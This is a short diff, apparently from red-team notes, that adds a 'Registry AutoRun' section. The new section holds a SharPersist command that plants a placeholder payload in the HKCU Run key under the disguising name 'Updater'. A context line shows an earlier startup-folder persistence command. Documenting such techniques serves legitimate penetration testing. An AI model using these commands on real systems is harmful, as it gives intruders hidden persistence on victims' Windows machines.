@@ -21,3 +21,10 @@ SharPersist.exe -t startupfolder -c "C:\Windows\System32\WindowsPowerShell\v1.0\
 ```
 
 
+# Registry AutoRun
+
+
+
+```
+SharPersist.exe -t reg -c "C:\ProgramData\<payload>.exe" -a "/q /n" -k "hkcurun" -v "Updater" -m add 
+```
